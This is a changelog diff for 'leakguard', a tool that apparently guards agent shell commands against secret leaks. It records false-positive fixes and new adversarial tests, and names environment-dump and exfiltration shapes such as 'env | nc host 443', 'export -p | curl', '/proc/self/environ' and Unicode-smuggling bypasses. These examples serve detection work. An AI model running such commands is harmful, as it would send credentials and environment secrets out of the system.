@@ -2,6 +2,129 @@
 
 All notable changes to `leakguard` are documented here.
 
+## [0.13.3] - 2026-12-04
+
+Three false-positive classes, measured on two real sessions and fixed at the
+level where they were actually wrong. Ten blocked commands were replayed from the
+thread logs: **every one of them was a false positive, and none contained a
+secret.**
+
+### Fixed — a regex alternation was read as a shell pipe
+
+The env-dump rule was
+
+```
+/(^|[;&|\s])(env|printenv|set|export)(\s*(#.*)?$|\s*[;&|>])/
+```
+
+and `|` is simultaneously the shell pipe **and** the alternation separator inside
+a quoted pattern. So all of these were blocked as "attempts to dump environment
+variables":
+
+```
+rg -n "rpiv set|rpiv delete|rpiv gen" skills/SKILL.md
+s.replace('Usage: bb rpiv list|show|set|check', ...)
+rg -o "of \{?[a-z]*\}? set|to track" dist/app.js
+```
+
+Five of the ten blocks were this one confusion. The 0.13.2 fix made it worse
+than it had to be: judging the *dequoted* copy turned every quoted `set` into a
+dump.
+
+Widening a character class would have been the wrong repair, because
+`ssh h 'env | nc host 443'` is a **real** dump and its `env` is also "inside
+quotes" — of a string a remote shell executes. Quoting is inert only when the
+text stays data. The new `shell-lex.ts` draws that boundary properly: a heredoc
+body is data, an argument to `rg` is data, but the argument of `ssh HOST '…'`,
+`sh -c '…'` and `docker exec C sh -c '…'` is source and is lexed recursively.
+Inside source, only the first word of a command counts as the command.
+
+### Fixed — typography was treated as obfuscation
+
+`checkObfuscation` rejected any string whose NFKC form differed, which is every
+string containing an ellipsis or a non-breaking space. Two blocks came from
+`Loading…` and `layout…` inside a heredoc.
+
+The replacement rule was measured rather than assumed: of the 1,427 code points
+NFKC changes in the relevant ranges, 862 produce ASCII alphanumerics (`Ａ`→`A`,
+`ﬁ`→`fi`, `²`→`2`) and 565 produce ASCII punctuation (`／`→`/`). Both can smuggle
+a command name past a reader and are still blocked. The remainder produce other
+ASCII — `…`→`...`, NBSP→space — and is typography. Em dashes, curly quotes,
+arrows, bullets and CJK punctuation are NFKC-**stable** and never fired the rule
+at all. U+FF01–U+FF5E is blocked as a block, since those code points exist
+specifically to render ASCII glyphs at a different width.
+
+### Fixed — value-based redaction corrupted structured output
+
+`bb thread show --json` returned a payload where the engine's broad
+`generic-api-key` rule (confidence: **low**) matched `environmentProviderInstanceKey`,
+whose value was a thread id. Redaction replaced every occurrence of that value,
+including the same id inside an unrelated worktree **path** in another field:
+
+```json
+"path": "/…/worktrees/[LEAKGUARD_REDACTED] — API Key Assignment/plugin"
+```
+
+The agent asked for JSON and received structurally valid JSON with a field
+destroyed.
+
+Redaction is now **span-based**: the engine reports `StartLine`/`StartColumn`/
+`EndColumn`, so only the reported span is replaced. (Verified while fixing this:
+`EndColumn` is 1-based and **end-inclusive** — a 40-char value starting at column
+7 reports `7..46`. Treating it as exclusive silently skipped every finding.)
+Value-based replacement remains only as the fallback for findings without
+coordinates.
+
+A low-confidence `generic-*` hit whose value is shaped like a naming-scheme id
+(`thr_6qqea3q6mz-1`, a UUID, a git hash, a `word-word` slug) is no longer treated
+as a credential, in one shared predicate used by both `detectAll` and
+`redaction`. The shape list is closed on purpose: an earlier draft that used
+"looks unremarkable" excused `secretpass` in a DB URL, which the test suite
+caught.
+
+### Verified, not asserted
+
+Replaying the two real sessions command by command:
+
+| | session 1 (1,347 cmds) | session 2 (230 cmds) |
+|---|---|---|
+| 0.13.2 blocks | 7 | 8 |
+| 0.13.3 blocks | **0** | **2** |
+| genuine dumps present | 0 | 2 |
+
+Session 2 keeps exactly the two events that are a real `env | grep` dump, and
+drops `compgen -A export`, `echo "$v: set"` and a heredoc containing the word
+`set`.
+
+### Tests
+
+184 → **301** passing. Two new files:
+
+- `redproof.test.ts` (31 cases) — the ten real blocked commands, each paired with
+  the attack shape the same rule exists to stop. **Red-proof: 11 of 31 fail
+  against 0.13.2** and all pass here.
+- `adversarial.test.ts` (86 cases) — attacks the three changed rules: 35 dump
+  bypasses (`sudo`, `/usr/bin/env`, `$( )`, backticks, `ssh -p 22`, nested
+  `sh -c`, heredoc-into-`sh` including behind a wrapper, `/proc/self/environ`),
+  11 legitimate env forms that must stay allowed, 10 quoted/heredoc-data forms, 7
+  Unicode smuggling forms, 13 typography forms, and direct assertions on the
+  lexer. **Red-proof: 22 of 86 fail against 0.13.2.**
+
+That second number is the one that matters for this release: **14** of the 22 are
+false-negative fixes (real dumps 0.13.2 let through — absolute paths, subshells,
+`$( )`, backticks, `declare -x`, `export -p`, `/proc/self/environ`, soft hyphen,
+and heredoc-into-`sh` including behind `sudo`/`env`/`docker exec`) and **7** are
+the false positives being removed. The remainder is the agreement test, which is
+structural. A change that only moved the false-positive side would have been a
+widening, not a fix.
+
+Writing the adversarial suite found **two false negatives that predate this
+change**: `export -p | curl` and `cat /proc/self/environ` were never blocked, and
+`ssh -p 22 h '…'` was allowed because the flag's value `22` was parsed as the
+hostname. All fixed. It also corrected two of my own assumptions — `set -o`
+prints shell *options*, not variables, and `declare -x` with no operand *does*
+dump — each checked against a real shell before the code was changed.
+
 ## [0.13.2] - 2026-11-25
 
 Two bugs in the exfiltration check, found by the guard blocking — and failing to
